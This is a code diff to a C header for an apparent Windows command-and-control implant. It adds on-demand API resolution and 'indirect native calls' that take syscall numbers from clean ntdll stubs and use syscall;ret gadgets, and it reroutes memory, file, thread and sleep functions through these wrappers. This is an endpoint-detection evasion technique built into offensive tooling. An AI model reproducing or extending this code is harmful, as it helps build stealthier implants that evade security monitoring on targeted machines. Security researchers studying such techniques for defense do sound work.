@@ -8,6 +8,9 @@
 
 #define WIN32_LEAN_AND_MEAN
 
+#include <stddef.h>
+#include <stdint.h>
+
 // clang-format off
 #include <winsock2.h>
 #include <windows.h>
@@ -31,8 +34,69 @@ typedef struct c2_win_api {
 
 extern c2_win_api c2_wa;
 
-/* Resolve the table once. Returns 0 on success. */
+/* Module groups resolved on first use, not at startup. KERNEL32 is the base
+ * table every caller may assume; the rest are loaded by the code that needs
+ * them (identity, network facts, sockets, CSPRNG). */
+enum {
+  C2_WIN_API_KERNEL32 = 1u << 0,
+  C2_WIN_API_ADVAPI32 = 1u << 1,
+  C2_WIN_API_IPHLPAPI = 1u << 2,
+  C2_WIN_API_WS2_32 = 1u << 3,
+  C2_WIN_API_BCRYPT = 1u << 4,
+  C2_WIN_API_ALL = (1u << 5) - 1,
+};
+
+/* Resolve the base table (kernel32). Returns 0 on success. */
 int c2_win_api_init(void);
+
+/* Resolve one or more groups. Returns 0 when every requested group is ready. */
+int c2_win_api_ensure(unsigned groups);
+
+/*
+ * Indirect native calls. Memory and sleep go through ntdll stubs when their
+ * SSNs can be read from a clean stub and a syscall;ret gadget exists; each
+ * helper otherwise falls back to the Win32 entry point.
+ */
+int c2_win_syscall_init(void);
+int c2_win_syscall_ready(void);
+void *c2_win_alloc(void *preferred, size_t size, uint32_t protect);
+int c2_win_protect(void *base, size_t size, uint32_t protect, DWORD *old);
+int c2_win_free(void *base);
+void c2_win_sleep_ms(uint32_t ms);
+int c2_win_query_process_basic(void *info, uint32_t len, uint32_t *returned);
+HANDLE c2_win_create_file_a(LPCSTR name, DWORD access, DWORD share,
+                            LPSECURITY_ATTRIBUTES security, DWORD disposition,
+                            DWORD flags, HANDLE template_file);
+BOOL c2_win_delete_file_a(LPCSTR name);
+DWORD c2_win_get_file_attributes_a(LPCSTR name);
+BOOL c2_win_create_directory_a(LPCSTR path, LPSECURITY_ATTRIBUTES security);
+BOOL c2_win_move_file_ex_a(LPCSTR from, LPCSTR to, DWORD flags);
+typedef struct {
+  uint32_t attributes;
+  uint64_t size;
+  int64_t last_write_filetime;
+} c2_win_file_stat;
+int c2_win_stat_file(const char *path, c2_win_file_stat *out);
+typedef int (*c2_win_dir_name_cb)(void *ctx, const char *name);
+/* Returns 1 when the native enumerator handled the directory (possibly
+ * empty), -1 when it is unavailable and the caller must use Win32. */
+int c2_win_list_dir(const char *path, c2_win_dir_name_cb cb, void *ctx);
+/* 1 elevated, 0 not elevated, -1 when the native path is unavailable. */
+int c2_win_token_elevated(void);
+HANDLE c2_win_create_thread(LPSECURITY_ATTRIBUTES security, SIZE_T stack,
+                            LPTHREAD_START_ROUTINE start, LPVOID arg,
+                            DWORD flags, LPDWORD thread_id);
+BOOL c2_win_read_file(HANDLE file, LPVOID buf, DWORD to_read, LPDWORD read,
+                      LPOVERLAPPED overlapped);
+BOOL c2_win_write_file(HANDLE file, LPCVOID buf, DWORD to_write,
+                       LPDWORD written, LPOVERLAPPED overlapped);
+BOOL c2_win_set_file_pointer_ex(HANDLE file, LARGE_INTEGER distance,
+                                PLARGE_INTEGER new_pos, DWORD method);
+BOOL c2_win_get_file_size_ex(HANDLE file, PLARGE_INTEGER size);
+BOOL c2_win_close_handle(HANDLE handle);
+BOOL c2_win_flush_instruction_cache(HANDLE process, PVOID base, SIZE_T size);
+void c2_win_get_system_time_as_file_time(LPFILETIME time);
+DWORD c2_win_wait_for_single_object(HANDLE handle, DWORD milliseconds);
 
 #ifndef C2_WIN_API_NO_MACROS
 #define GetCommandLineA() c2_wa.get_command_line_a()
@@ -41,40 +105,40 @@ int c2_win_api_init(void);
 #define GetLastError() c2_wa.get_last_error()
 #define GetTickCount64() c2_wa.get_tick_count64()
 
-#define CloseHandle(...) c2_wa.close_handle(__VA_ARGS__)
-#define CreateDirectoryA(...) c2_wa.create_directory_a(__VA_ARGS__)
-#define CreateFileA(...) c2_wa.create_file_a(__VA_ARGS__)
-#define CreateThread(...) c2_wa.create_thread(__VA_ARGS__)
-#define DeleteFileA(...) c2_wa.delete_file_a(__VA_ARGS__)
+#define CloseHandle(...) c2_win_close_handle(__VA_ARGS__)
+#define CreateDirectoryA(...) c2_win_create_directory_a(__VA_ARGS__)
+#define CreateFileA(...) c2_win_create_file_a(__VA_ARGS__)
+#define CreateThread(...) c2_win_create_thread(__VA_ARGS__)
+#define DeleteFileA(...) c2_win_delete_file_a(__VA_ARGS__)
 #define ExitProcess(...) c2_wa.exit_process(__VA_ARGS__)
 #define FindClose(...) c2_wa.find_close(__VA_ARGS__)
 #define FindFirstFileA(...) c2_wa.find_first_file_a(__VA_ARGS__)
 #define FindNextFileA(...) c2_wa.find_next_file_a(__VA_ARGS__)
-#define FlushInstructionCache(...) c2_wa.flush_instruction_cache(__VA_ARGS__)
+#define FlushInstructionCache(...) c2_win_flush_instruction_cache(__VA_ARGS__)
 #define GetComputerNameA(...) c2_wa.get_computer_name_a(__VA_ARGS__)
 #define GetCurrentDirectoryA(...) c2_wa.get_current_directory_a(__VA_ARGS__)
 #define GetEnvironmentVariableA(...)                                           \
   c2_wa.get_environment_variable_a(__VA_ARGS__)
-#define GetFileAttributesA(...) c2_wa.get_file_attributes_a(__VA_ARGS__)
+#define GetFileAttributesA(...) c2_win_get_file_attributes_a(__VA_ARGS__)
 #define GetFileInformationByHandle(...)                                        \
   c2_wa.get_file_information_by_handle(__VA_ARGS__)
-#define GetFileSizeEx(...) c2_wa.get_file_size_ex(__VA_ARGS__)
+#define GetFileSizeEx(...) c2_win_get_file_size_ex(__VA_ARGS__)
 #define GetSystemDirectoryA(...) c2_wa.get_system_directory_a(__VA_ARGS__)
 #define GetSystemInfo(...) c2_wa.get_system_info(__VA_ARGS__)
 #define GetSystemTimeAsFileTime(...)                                           \
-  c2_wa.get_system_time_as_file_time(__VA_ARGS__)
+  c2_win_get_system_time_as_file_time(__VA_ARGS__)
 #define GetTimeZoneInformation(...) c2_wa.get_time_zone_information(__VA_ARGS__)
-#define MoveFileExA(...) c2_wa.move_file_ex_a(__VA_ARGS__)
+#define MoveFileExA(...) c2_win_move_file_ex_a(__VA_ARGS__)
 #define MultiByteToWideChar(...) c2_wa.multi_byte_to_wide_char(__VA_ARGS__)
-#define ReadFile(...) c2_wa.read_file(__VA_ARGS__)
+#define ReadFile(...) c2_win_read_file(__VA_ARGS__)
 #define SetCurrentDirectoryA(...) c2_wa.set_current_directory_a(__VA_ARGS__)
-#define SetFilePointerEx(...) c2_wa.set_file_pointer_ex(__VA_ARGS__)
-#define Sleep(...) c2_wa.sleep(__VA_ARGS__)
-#define VirtualAlloc(...) c2_wa.virtual_alloc(__VA_ARGS__)
-#define VirtualFree(...) c2_wa.virtual_free(__VA_ARGS__)
-#define VirtualProtect(...) c2_wa.virtual_protect(__VA_ARGS__)
-#define WaitForSingleObject(...) c2_wa.wait_for_single_object(__VA_ARGS__)
-#define WriteFile(...) c2_wa.write_file(__VA_ARGS__)
+#define SetFilePointerEx(...) c2_win_set_file_pointer_ex(__VA_ARGS__)
+#define Sleep(...) c2_win_sleep_ms(__VA_ARGS__)
+#define VirtualAlloc(...) c2_win_alloc(__VA_ARGS__)
+#define VirtualFree(...) c2_win_free(__VA_ARGS__)
+#define VirtualProtect(...) c2_win_protect(__VA_ARGS__)
+#define WaitForSingleObject(...) c2_win_wait_for_single_object(__VA_ARGS__)
+#define WriteFile(...) c2_win_write_file(__VA_ARGS__)
 
 #define GetUserNameA(...) c2_wa.get_user_name_a(__VA_ARGS__)
 #define OpenProcessToken(...) c2_wa.open_process_token(__VA_ARGS__)
